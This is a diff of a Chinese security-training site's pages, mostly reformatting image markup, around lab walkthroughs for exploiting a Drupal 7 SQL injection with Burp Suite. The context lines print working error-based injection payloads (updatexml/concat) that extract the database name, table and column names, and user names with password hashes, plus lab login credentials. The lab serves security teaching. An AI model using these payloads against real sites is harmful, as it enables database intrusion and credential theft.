@@ -28,14 +28,12 @@
 <li>交换机/路由：交换机 2台；路由器 1台；</li>
 <li>软件：火狐浏览器，BurpSuite</li>
 </ul>
-<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9fca04f36963.webp">
-        <img src="/images/security/sec-9fca04f36963.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：【实验拓扑】 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
-    </a>
-</div>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9fca04f36963.webp">
+    <img src="/images/security/sec-9fca04f36963.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：【实验拓扑】 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+</a>
 </p>
 <blockquote>
 <p>注：为展现拓扑完整性，拓扑中为实验的拓扑启动的是子任务实验（中灰色部分表示为未启动状态，蓝色部分表示为启动状态）。</p>
@@ -47,131 +45,105 @@
 </ol>
 <h2 id="实验预期">【实验预期】</h2><p>能够利用Burp Suite工具构造恶意请求数据包，对目标网站SQL注入漏洞进行利用，获取目标网站数据库名称、数据表名称、字段名称和详细数据等相关信息。</p>
 <h2 id="实验步骤">【实验步骤】</h2><h3 id="1访问目标网站并配置代理服务">1.访问目标网站并配置代理服务</h3><p>登录实验拓扑图左下角的【攻击机2-Windows】，选择并打开虚拟机桌面的火狐浏览器，在浏览器的地址栏中输入URL地址：<code>http://202.1.10.34:8080</code>并按回车键，页面显示网站的主页，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-ec231376a3cb.webp">
-        <img src="/images/security/sec-ec231376a3cb.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 2"
-             
-             loading="lazy" decoding="async" width="1440" height="866"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-ec231376a3cb.webp">
+    <img src="/images/security/sec-ec231376a3cb.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 2"
+         
+         loading="lazy" decoding="async" width="1440" height="866"/>
+</a>
 </p>
 <p>单击火狐浏览器右上角【三】图标，弹出菜单栏，单击选择【选项】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a48c18273a66.webp">
-        <img src="/images/security/sec-a48c18273a66.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 3"
-             
-             loading="lazy" decoding="async" width="462" height="1099"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a48c18273a66.webp">
+    <img src="/images/security/sec-a48c18273a66.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 3"
+         
+         loading="lazy" decoding="async" width="462" height="1099"/>
+</a>
 </p>
 <p>依次单击【常规】→网络设置的【设置】按钮，进入火狐浏览器代理窗口，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-214557d016d5.webp">
-        <img src="/images/security/sec-214557d016d5.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 4"
-             
-             loading="lazy" decoding="async" width="1440" height="921"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-214557d016d5.webp">
+    <img src="/images/security/sec-214557d016d5.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 4"
+         
+         loading="lazy" decoding="async" width="1440" height="921"/>
+</a>
 </p>
 <p>单击【手动配置代理】单选按钮，并单击【确定】按钮，完成浏览器代理服务配置，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-28c3c829dfe7.webp">
-        <img src="/images/security/sec-28c3c829dfe7.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 5"
-             
-             loading="lazy" decoding="async" width="1325" height="934"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-28c3c829dfe7.webp">
+    <img src="/images/security/sec-28c3c829dfe7.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 5"
+         
+         loading="lazy" decoding="async" width="1325" height="934"/>
+</a>
 </p>
 <p>双击桌面上的【BurpSuiteCommunity.exe】图标，打开Burp Suite工具，弹出窗口依次单击【Delete】→【Next】→【Start Burp】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9c9377f06cb4.webp">
-        <img src="/images/security/sec-9c9377f06cb4.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 6"
-             
-             loading="lazy" decoding="async" width="824" height="626"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9c9377f06cb4.webp">
+    <img src="/images/security/sec-9c9377f06cb4.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 6"
+         
+         loading="lazy" decoding="async" width="824" height="626"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-f657edcef315.webp">
-        <img src="/images/security/sec-f657edcef315.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 7"
-             
-             loading="lazy" decoding="async" width="1438" height="952"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-f657edcef315.webp">
+    <img src="/images/security/sec-f657edcef315.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 7"
+         
+         loading="lazy" decoding="async" width="1438" height="952"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-0a66ebd8c387.webp">
-        <img src="/images/security/sec-0a66ebd8c387.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 8"
-             
-             loading="lazy" decoding="async" width="1440" height="952"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-0a66ebd8c387.webp">
+    <img src="/images/security/sec-0a66ebd8c387.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 8"
+         
+         loading="lazy" decoding="async" width="1440" height="952"/>
+</a>
 </p>
 <p>弹出Burp Suite工具窗口后，单击【Proxy】选项卡，并单击【Options】选项卡，查看Burp Suite工具代理配置是否与火狐浏览器代理服务配置一致，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-3da6c0d36504.webp">
-        <img src="/images/security/sec-3da6c0d36504.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 9"
-             
-             loading="lazy" decoding="async" width="1440" height="489"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-3da6c0d36504.webp">
+    <img src="/images/security/sec-3da6c0d36504.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：1.访问目标网站并配置代理服务 配图 9"
+         
+         loading="lazy" decoding="async" width="1440" height="489"/>
+</a>
 </p>
 <h3 id="2用户登录请求数据包抓取">2.用户登录请求数据包抓取</h3><p>单击【Intercept】选项卡，并单击【Intercept is off】按钮，将【Interccept is off】按钮状态修改为【Interccept is on】状态按钮，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-6582fa5dd746.webp">
-        <img src="/images/security/sec-6582fa5dd746.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 10"
-             
-             loading="lazy" decoding="async" width="1041" height="266"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-6582fa5dd746.webp">
+    <img src="/images/security/sec-6582fa5dd746.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 10"
+         
+         loading="lazy" decoding="async" width="1041" height="266"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-23e813144bcf.webp">
-        <img src="/images/security/sec-23e813144bcf.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 11"
-             
-             loading="lazy" decoding="async" width="1417" height="265"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-23e813144bcf.webp">
+    <img src="/images/security/sec-23e813144bcf.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 11"
+         
+         loading="lazy" decoding="async" width="1417" height="265"/>
+</a>
 </p>
 <p>回到在浏览器页面在Username中填写用户名为“admin”，填写Password内容为“admin”，并按【Login】按钮，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-54bc5940e32c.webp">
-        <img src="/images/security/sec-54bc5940e32c.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 12"
-             
-             loading="lazy" decoding="async" width="672" height="1003"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-54bc5940e32c.webp">
+    <img src="/images/security/sec-54bc5940e32c.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 12"
+         
+         loading="lazy" decoding="async" width="672" height="1003"/>
+</a>
 </p>
 <p>返回Burp Sutie工具，发现登录请求数据包已被成功抓取，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-37627f7e9062.webp">
-        <img src="/images/security/sec-37627f7e9062.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 13"
-             
-             loading="lazy" decoding="async" width="1440" height="621"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-37627f7e9062.webp">
+    <img src="/images/security/sec-37627f7e9062.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 13"
+         
+         loading="lazy" decoding="async" width="1440" height="621"/>
+</a>
 </p>
 <p>为了能够多次构造恶意请求数据包，可以将数据包发送至Repeater模块。在数据包内容窗口中，右键单击空白处，在所弹出的快捷菜单中选择【Send to Repeater】选项，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-24ac20292f3f.webp">
-        <img src="/images/security/sec-24ac20292f3f.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 14"
-             
-             loading="lazy" decoding="async" width="1440" height="550"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-24ac20292f3f.webp">
+    <img src="/images/security/sec-24ac20292f3f.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：2.用户登录请求数据包抓取 配图 14"
+         
+         loading="lazy" decoding="async" width="1440" height="550"/>
+</a>
 </p>
 <h3 id="3构造恶意请求数据包获取目标网站数据库相关信息">3.构造恶意请求数据包，获取目标网站数据库相关信息</h3><p>首先左侧的第15行代码的【Log+in】结尾处加POC以下语句,并单击【Send】按钮，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -182,24 +154,20 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">&amp;name[0 or updatexml(0,concat(0xa,(database())),0)%23]=bob&amp;name[0]=a
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-aab5ae3ae132.webp">
-        <img src="/images/security/sec-aab5ae3ae132.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 15"
-             
-             loading="lazy" decoding="async" width="850" height="958"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-aab5ae3ae132.webp">
+    <img src="/images/security/sec-aab5ae3ae132.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 15"
+         
+         loading="lazy" decoding="async" width="850" height="958"/>
+</a>
 </p>
 <p>单击在右侧【Response】下方的【Raw】，找到第74行代码，其中database()函数会查询当前网站服务所使用的数据库名称。目标响应后，可发现右侧回显结果后半部分爆出数据库Drupal，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-d49c1ed79f0d.webp">
-        <img src="/images/security/sec-d49c1ed79f0d.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 16"
-             
-             loading="lazy" decoding="async" width="1440" height="834"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-d49c1ed79f0d.webp">
+    <img src="/images/security/sec-d49c1ed79f0d.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 16"
+         
+         loading="lazy" decoding="async" width="1440" height="834"/>
+</a>
 </p>
 <p>在左侧的第15行代码的【Log+in】结尾处修改POC为以下语句,并单击【Send】按钮，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -210,24 +178,20 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">&amp;name[0 or updatexml(0,concat(0xa,(SELECT table_name FROM information_schema.tables WHERE  table_schema like database()limit 70,1)),0)%23]=bob&amp;name[0]=a
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e4fa0deeeecd.webp">
-        <img src="/images/security/sec-e4fa0deeeecd.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 17"
-             
-             loading="lazy" decoding="async" width="844" height="957"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e4fa0deeeecd.webp">
+    <img src="/images/security/sec-e4fa0deeeecd.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 17"
+         
+         loading="lazy" decoding="async" width="844" height="957"/>
+</a>
 </p>
 <p>在右侧【Response】找到第73行代码，构造POC后爆出drupal数据库中用于存储登录用户的数据表。修改数据包内容，将pass字段后面的内容替换为所构造的POC内容并重新发送请求。通过借助MySQL自带的information_schema数据库查询目标服务drupal数据库下的数据表信息。可以发现当前drupal数据库中存在一个用于登录用户的users数据表。如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a37ec1db786b.webp">
-        <img src="/images/security/sec-a37ec1db786b.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 18"
-             
-             loading="lazy" decoding="async" width="1440" height="770"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a37ec1db786b.webp">
+    <img src="/images/security/sec-a37ec1db786b.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 18"
+         
+         loading="lazy" decoding="async" width="1440" height="770"/>
+</a>
 </p>
 <p>在左侧的第15行代码的【Log+in】结尾处修改POC为以下语句,并单击【Send】按钮，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -238,24 +202,20 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">&amp;name[0 or updatexml(0,concat(0xa,(SELECT group_concat(column_name) FROM information_schema.columns WHERE  table_schema like database()and table_name like&#39;users&#39;)),0)%23]=bob&amp;name[0]=a
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e82a7d6d708a.webp">
-        <img src="/images/security/sec-e82a7d6d708a.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 19"
-             
-             loading="lazy" decoding="async" width="847" height="931"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e82a7d6d708a.webp">
+    <img src="/images/security/sec-e82a7d6d708a.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 19"
+         
+         loading="lazy" decoding="async" width="847" height="931"/>
+</a>
 </p>
 <p>在右侧【Response】找到第73行代码，构造POC后爆出users数据表中存在的字段名称。修改数据包内容，将pass字段后面的内容替换为所构造的POC内容并重新发送请求。如下图所示，可以发现当前users数据表中存在的字段名称分别为uid、name、pass、mail、theme、signat。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-d18a65a73395.webp">
-        <img src="/images/security/sec-d18a65a73395.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 20"
-             
-             loading="lazy" decoding="async" width="1440" height="774"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-d18a65a73395.webp">
+    <img src="/images/security/sec-d18a65a73395.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 20"
+         
+         loading="lazy" decoding="async" width="1440" height="774"/>
+</a>
 </p>
 <p>在左侧的第15行代码的【Log+in】结尾处修改POC为以下语句,并单击【Send】按钮，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -266,24 +226,20 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">&amp;name[0 or updatexml(0,concat(0xa,substring((SELECT group_concat(name,&#39; &#39;,pass) FROM users),1,60)),0)%23]=bob&amp;name[0]=a
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7abe04d7c84d.webp">
-        <img src="/images/security/sec-7abe04d7c84d.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 21"
-             
-             loading="lazy" decoding="async" width="843" height="976"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7abe04d7c84d.webp">
+    <img src="/images/security/sec-7abe04d7c84d.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 21"
+         
+         loading="lazy" decoding="async" width="843" height="976"/>
+</a>
 </p>
 <p>在右侧【Response】找到第73行代码，构造POC后爆出users数据表中所有字段数据信息。根据上一步骤查询出的字段，选择用处比较大的字段（name、pass）进行查看，将pass字段后面的内容替换为POC内容，查询出usres表中相关字段的值。可以发现当前users数据表中存在一个名为admin的用户。如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-d073fd6ba8e2.webp">
-        <img src="/images/security/sec-d073fd6ba8e2.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 22"
-             
-             loading="lazy" decoding="async" width="1440" height="767"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-d073fd6ba8e2.webp">
+    <img src="/images/security/sec-d073fd6ba8e2.webp"
+         alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 22"
+         
+         loading="lazy" decoding="async" width="1440" height="767"/>
+</a>
 </p>
 <h2 id="实验结论">【实验结论】</h2><p>通过上述实验操作，能够利用Burp Suite工具抓取并构造恶意请求数据包对目标网站进行SQL注入漏洞利用，获取到目标网站管理员名称以及口令信息，满足实验预期要求。</p>
 ]]></content:encoded>
@@ -308,132 +264,104 @@
 </ul>
 <h2 id="软件工具">【软件工具】</h2><p>Drupal、Burp Suite</p>
 <h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-792573ef50fe.webp">
-        <img src="/images/security/sec-792573ef50fe.webp"
-             alt="Drupal CMS 漏洞：【实验拓扑】 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="662" height="274"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-792573ef50fe.webp">
+    <img src="/images/security/sec-792573ef50fe.webp"
+         alt="Drupal CMS 漏洞：【实验拓扑】 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="662" height="274"/>
+</a>
 </p>
 <h2 id="实验思路">【实验思路】</h2><p>Drupal CMS SQL注入爆数据。</p>
-<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-drupal-cms-sql注入爆数据">1. Drupal CMS SQL注入爆数据</h3><h4 id="1-登录拓扑图右侧的目标主机账号密码administratorcom1234双击桌面左侧phpstudy图标单击启动按钮开启phpstudy服务如图所示">（1） 登录拓扑图右侧的目标主机，账号/密码：administrator/com.1234，双击桌面左侧phpStudy图标，单击【启动】按钮，开启phpstudy服务，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e57244b08ab0.webp">
-        <img src="/images/security/sec-e57244b08ab0.webp"
-             alt="Drupal CMS 漏洞：（1） 登录拓扑图右侧的目标主机，账号/密码：administrator/com.1234…"
-             
-             loading="lazy" decoding="async" width="745" height="502"/>
-    </a>
-</div>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-drupal-cms-sql注入爆数据">1. Drupal CMS SQL注入爆数据</h3><h4 id="1-登录拓扑图右侧的目标主机账号密码administratorcom1234双击桌面左侧phpstudy图标单击启动按钮开启phpstudy服务如图所示">（1） 登录拓扑图右侧的目标主机，账号/密码：administrator/com.1234，双击桌面左侧phpStudy图标，单击【启动】按钮，开启phpstudy服务，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e57244b08ab0.webp">
+    <img src="/images/security/sec-e57244b08ab0.webp"
+         alt="Drupal CMS 漏洞：（1） 登录拓扑图右侧的目标主机，账号/密码：administrator/com.1234…"
+         
+         loading="lazy" decoding="async" width="745" height="502"/>
+</a>
 </p>
-<h4 id="2-登录拓扑图左侧的攻击端主机账号密码administratorcom1234打开火狐浏览器在地址栏中输入http192168110drupal访问目标主机搭建的网站如图所示可看见一个用户登录的界面drupal70至73版本中database-abstraction-api的-expandarguments函数没有正确构造预准备的语句这使远程攻击者有可乘之机">（2） 登录拓扑图左侧的攻击端主机，账号/密码：administrator/com.1234。打开火狐浏览器，在地址栏中输入http://192.168.1.10/Drupal，访问目标主机搭建的网站，如图所示。可看见一个用户登录的界面，Drupal7.0至7.3版本中database abstraction API的 expandArguments函数没有正确构造预准备的语句，这使远程攻击者有可乘之机。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-f0844d582c8f.webp">
-        <img src="/images/security/sec-f0844d582c8f.webp"
-             alt="Drupal CMS 漏洞：（2） 登录拓扑图左侧的攻击端主机，账号/密码：administrator/com.123…"
-             
-             loading="lazy" decoding="async" width="1440" height="706"/>
-    </a>
-</div>
+<h4 id="2-登录拓扑图左侧的攻击端主机账号密码administratorcom1234打开火狐浏览器在地址栏中输入http192168110drupal访问目标主机搭建的网站如图所示可看见一个用户登录的界面drupal70至73版本中database-abstraction-api的-expandarguments函数没有正确构造预准备的语句这使远程攻击者有可乘之机">（2） 登录拓扑图左侧的攻击端主机，账号/密码：administrator/com.1234。打开火狐浏览器，在地址栏中输入http://192.168.1.10/Drupal，访问目标主机搭建的网站，如图所示。可看见一个用户登录的界面，Drupal7.0至7.3版本中database abstraction API的 expandArguments函数没有正确构造预准备的语句，这使远程攻击者有可乘之机。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-f0844d582c8f.webp">
+    <img src="/images/security/sec-f0844d582c8f.webp"
+         alt="Drupal CMS 漏洞：（2） 登录拓扑图左侧的攻击端主机，账号/密码：administrator/com.123…"
+         
+         loading="lazy" decoding="async" width="1440" height="706"/>
+</a>
 </p>
-<h4 id="3-设置浏览器代理单击浏览器右上角打开菜单按钮选中下拉菜单的选项按钮进入设置如图所示">（3） 设置浏览器代理。单击浏览器右上角【打开菜单】按钮，选中下拉菜单的【选项】按钮，进入设置，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a48c18273a66.webp">
-        <img src="/images/security/sec-a48c18273a66.webp"
-             alt="Drupal CMS 漏洞：（3） 设置浏览器代理。单击浏览器右上角【打开菜单】按钮，选中下拉菜单的【选项】按钮，进入…"
-             
-             loading="lazy" decoding="async" width="462" height="1099"/>
-    </a>
-</div>
+<h4 id="3-设置浏览器代理单击浏览器右上角打开菜单按钮选中下拉菜单的选项按钮进入设置如图所示">（3） 设置浏览器代理。单击浏览器右上角【打开菜单】按钮，选中下拉菜单的【选项】按钮，进入设置，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a48c18273a66.webp">
+    <img src="/images/security/sec-a48c18273a66.webp"
+         alt="Drupal CMS 漏洞：（3） 设置浏览器代理。单击浏览器右上角【打开菜单】按钮，选中下拉菜单的【选项】按钮，进入…"
+         
+         loading="lazy" decoding="async" width="462" height="1099"/>
+</a>
 </p>
-<h4 id="4-页面最底下有网络设置选项点击设置e按钮进入连接设置如图所示">（4） 页面最底下有【网络设置】选项，点击【设置…(E)】按钮进入连接设置，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-214557d016d5.webp">
-        <img src="/images/security/sec-214557d016d5.webp"
-             alt="Drupal CMS 漏洞：（4） 页面最底下有【网络设置】选项，点击【设置…(E)】按钮进入连接设置，如图所示。 配图 5"
-             
-             loading="lazy" decoding="async" width="1440" height="921"/>
-    </a>
-</div>
+<h4 id="4-页面最底下有网络设置选项点击设置e按钮进入连接设置如图所示">（4） 页面最底下有【网络设置】选项，点击【设置…(E)】按钮进入连接设置，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-214557d016d5.webp">
+    <img src="/images/security/sec-214557d016d5.webp"
+         alt="Drupal CMS 漏洞：（4） 页面最底下有【网络设置】选项，点击【设置…(E)】按钮进入连接设置，如图所示。 配图 5"
+         
+         loading="lazy" decoding="async" width="1440" height="921"/>
+</a>
 </p>
-<h4 id="5-在连接设置页面选中手动代理配置前的单选按钮再将配置设置为如图所示注不使用代理n文本框内容为空设置完毕后单击确定按钮">（5） 在连接设置页面，选中手动代理配置前的单选按钮，再将配置设置为如图所示，注：【不使用代理：(N)】文本框内容为空，设置完毕后单击【确定】按钮。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-380b0b3455bb.webp">
-        <img src="/images/security/sec-380b0b3455bb.webp"
-             alt="Drupal CMS 漏洞：（5） 在连接设置页面，选中手动代理配置前的单选按钮，再将配置设置为如图所示，注：【不使用…"
-             
-             loading="lazy" decoding="async" width="1393" height="865"/>
-    </a>
-</div>
+<h4 id="5-在连接设置页面选中手动代理配置前的单选按钮再将配置设置为如图所示注不使用代理n文本框内容为空设置完毕后单击确定按钮">（5） 在连接设置页面，选中手动代理配置前的单选按钮，再将配置设置为如图所示，注：【不使用代理：(N)】文本框内容为空，设置完毕后单击【确定】按钮。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-380b0b3455bb.webp">
+    <img src="/images/security/sec-380b0b3455bb.webp"
+         alt="Drupal CMS 漏洞：（5） 在连接设置页面，选中手动代理配置前的单选按钮，再将配置设置为如图所示，注：【不使用…"
+         
+         loading="lazy" decoding="async" width="1393" height="865"/>
+</a>
 </p>
-<h4 id="6-启动攻击端主机桌面上的burp-suite工具双击桌面左侧burpsuite文件夹再双击burpsuite_communityjar程序打开burp-suite工具如图所示单击对话框中的leave按钮再单击对话框中的next按钮如图所示最后单击start-burp按钮如图所示">（6） 启动攻击端主机桌面上的Burp Suite工具。双击桌面左侧Burpsuite文件夹，再双击burpsuite_community.jar程序，打开Burp Suite工具，如图所示。单击对话框中的Leave按钮，再单击对话框中的Next按钮，如图所示，最后单击Start Burp按钮，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-0190caf85b74.webp">
-        <img src="/images/security/sec-0190caf85b74.webp"
-             alt="Drupal CMS 漏洞：（6） 启动攻击端主机桌面上的Burp Suite工具。双击桌面左侧Burpsuite文件…"
-             
-             loading="lazy" decoding="async" width="1440" height="333"/>
-    </a>
-</div>
